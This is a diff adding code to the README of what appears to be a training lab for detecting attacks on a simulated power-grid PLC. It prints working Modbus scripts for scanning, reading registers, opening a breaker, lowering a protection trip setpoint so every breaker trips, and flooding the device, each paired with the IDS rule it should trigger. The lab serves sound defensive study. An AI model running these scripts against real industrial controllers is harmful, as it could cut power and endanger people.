@@ -133,6 +133,23 @@ Six attacks run in the order a real intrusion would follow: **find → read → 
 > [!TIP]
 > **Two ways to run each attack.** Click its button on the **Attacker** page (`/attacker`) and watch the output stream live, **or** run it in a terminal from the project folder. The terminal commands below are what the buttons run under the hood — both come from the attacker host `172.30.0.66`.
 
+Every Python attack shares one helper — `common.py` — so each script is just the one Modbus call that matters. It reads the PLC address from the `PLC_HOST` env var (default `172.30.0.10`) and opens a plain Modbus/TCP socket; note there is **no login step**, because the protocol has none.
+
+```python
+# attacker/scripts/common.py
+import os
+from pymodbus.client import ModbusTcpClient
+
+PLC  = os.getenv("PLC_HOST", "172.30.0.10")
+PORT = int(os.getenv("PLC_PORT", "502"))
+
+def connect() -> ModbusTcpClient:
+    c = ModbusTcpClient(PLC, port=PORT, timeout=3)
+    if not c.connect():
+        raise SystemExit(f"cannot reach PLC at {PLC}:{PORT}")
+    return c
+```
+
 <details>
 <summary><b>1 · Recon &amp; fingerprint</b> &nbsp;—&nbsp; 🟢 Low &nbsp;·&nbsp; MITRE <code>T0846</code>, <code>T0888</code></summary>
 
@@ -145,6 +162,14 @@ Six attacks run in the order a real intrusion would follow: **find → read → 
 ```bash
 # Attacker page: click "Launch · Recon & fingerprint"
 docker compose exec attacker sh scripts/1_recon.sh
+```
+
+<b>The code that runs</b> — `attacker/scripts/1_recon.sh`:
+
+```sh
+nmap -sS -p 502 --open 172.30.0.0/24                              # who speaks Modbus?
+nmap -sS --top-ports 100 172.30.0.10                             # what else is open on the PLC?
+nmap -sS -sV -p 502 --script modbus-discover 172.30.0.10         # ask the device who it is (FC 17/43)
 ```
 
 **Should trigger:** port scan (`1000008`), connection from unknown host (`1000007`), device fingerprinting FC 17 & FC 43 (`1000005`/`1000006`), read from non-HMI host (`1000004`).
@@ -164,6 +189,19 @@ docker compose exec attacker sh scripts/1_recon.sh
 docker compose exec attacker python scripts/2_read_all.py
 ```
 
+<b>The code that runs</b> — `attacker/scripts/2_read_all.py`:
+
+```python
+from common import connect
+
+c  = connect()
+hr = c.read_holding_registers(0, count=11, slave=1).registers   # FC 3: all 11 registers
+co = c.read_coils(0, count=3, slave=1).bits[:3]                  # FC 1: the 3 breaker coils
+print(f"voltage={hr[0]} V  frequency={hr[1]/100} Hz  temperature={hr[2]} C")
+print(f"feeder currents={hr[3:6]} A  trip setpoint={hr[10]} C")
+print("breakers:", ["CLOSED" if b else "OPEN" for b in co])
+```
+
 **Should trigger:** read from non-HMI host (`1000004`).
 </details>
 
@@ -179,6 +217,15 @@ docker compose exec attacker python scripts/2_read_all.py
 ```bash
 # Attacker page: click "Launch · Open breaker 2"
 docker compose exec attacker python scripts/3_open_breaker.py
+```
+
+<b>The code that runs</b> — `attacker/scripts/3_open_breaker.py`:
+
+```python
+from common import connect
+
+c = connect()
+print(c.write_coil(1, False, slave=1))   # FC 5: coil 1 (breaker 2) -> OFF
 ```
 
 **Should trigger:** Modbus write from unauthorized host (`1000001`), breaker/coil-write command (`1000003`).
@@ -198,6 +245,17 @@ docker compose exec attacker python scripts/3_open_breaker.py
 docker compose exec attacker python scripts/4_lower_setpoint.py
 ```
 
+<b>The code that runs</b> — `attacker/scripts/4_lower_setpoint.py`:
+
+```python
+from common import connect
+
+c = connect()
+print("before:", c.read_holding_registers(10, count=1, slave=1).registers[0], "C")
+print(c.write_register(10, 20, slave=1))   # FC 6: trip setpoint 85 -> 20 C
+# the PLC now sees temp (~54 C) >= setpoint (20 C) and trips every breaker itself
+```
+
 **Should trigger:** write from unauthorized host (`1000001`), write to protection setpoint (`1000002`), and **CRITICAL setpoint below operating temperature (`1000010`)**.
 </details>
 
@@ -215,6 +273,27 @@ docker compose exec attacker python scripts/4_lower_setpoint.py
 docker compose exec attacker python scripts/5_flood.py
 ```
 
+<b>The code that runs</b> — `attacker/scripts/5_flood.py`:
+
+```python
+import threading, time
+from common import connect
+
+SECONDS, THREADS = 10, 8
+sent = [0] * THREADS
+
+def worker(i):
+    c = connect()
+    end = time.time() + SECONDS
+    while time.time() < end:
+        c.read_holding_registers(0, count=100, slave=1)   # 100-register read, as fast as possible
+        sent[i] += 1
+
+ts = [threading.Thread(target=worker, args=(i,)) for i in range(THREADS)]  # 8 parallel sockets
+[t.start() for t in ts]; [t.join() for t in ts]
+print(f"sent {sum(sent)} requests in {SECONDS}s ({sum(sent)//SECONDS}/s)")
+```
+
 **Should trigger:** Modbus request flood (`1000009`, rate threshold).
 </details>
 
@@ -230,6 +309,16 @@ docker compose exec attacker python scripts/5_flood.py
 ```bash
 # Attacker page: click "Launch · Restore to normal"
 docker compose exec attacker python scripts/6_restore.py
+```
+
+<b>The code that runs</b> — `attacker/scripts/6_restore.py`:
+
+```python
+from common import connect
+
+c = connect()
+print(c.write_register(10, 85, slave=1))              # FC 6:  setpoint back to 85 C
+print(c.write_coils(0, [True, True, True], slave=1))  # FC 15: reclose all 3 breakers
 ```
 
 **Should trigger:** write from unauthorized host (`1000001` ×2), write to protection setpoint (`1000002`), breaker/coil-write command (`1000003`).
